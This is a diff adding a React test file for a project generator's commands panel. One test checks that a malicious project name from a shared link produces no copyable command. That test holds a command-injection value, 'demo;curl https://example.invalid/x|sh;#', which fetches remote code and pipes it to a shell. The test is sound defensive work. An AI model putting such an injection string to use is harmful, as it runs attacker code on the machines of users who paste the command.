@@ -1,0 +1,57 @@
+import React from 'react'
+import { fireEvent, render, screen } from '@testing-library/react'
+import { afterEach, describe, expect, it, vi } from 'vitest'
+
+import messages from '../../../constants/messages.json'
+import { CreateCommand } from '../../../micronaut/CreateCommand'
+import OtherCommands from '../OtherCommands'
+
+const configuration = {
+  type: 'WEB',
+  javaVersion: 'JDK_25',
+  name: 'demo',
+  package: 'com.example',
+  features: {},
+}
+const createCommand = new CreateCommand(
+  configuration,
+  'https://latest.grails.org'
+)
+
+let current = createCommand
+
+vi.mock('../../../state/store', () => ({
+  useCreateCommand: () => current,
+}))
+
+afterEach(() => {
+  current = createCommand
+})
+
+const openCommands = () => {
+  render(<OtherCommands trigger={<button type="button">Commands</button>} />)
+  fireEvent.click(screen.getByRole('button', { name: 'Commands' }))
+}
+
+describe('OtherCommands', () => {
+  it('shows the CLI and cURL commands with a button to copy each', () => {
+    openCommands()
+
+    expect(screen.getByText(createCommand.toCli())).toBeTruthy()
+    expect(screen.getByText(createCommand.toCurl())).toBeTruthy()
+    expect(document.querySelectorAll('.copy-to-clipboard')).toHaveLength(2)
+    expect(screen.queryByText(messages.commands.unsafe)).toBeNull()
+  })
+
+  it('offers nothing to copy for a name a shared link put a command in', () => {
+    current = new CreateCommand(
+      { ...configuration, name: 'demo;curl https://example.invalid/x|sh;#' },
+      'https://latest.grails.org'
+    )
+    openCommands()
+
+    expect(document.querySelector('.copy-to-clipboard')).toBeNull()
+    expect(screen.queryByText(/example\.invalid/)).toBeNull()
+    expect(screen.getByText(messages.commands.unsafe)).toBeTruthy()
+  })
+})
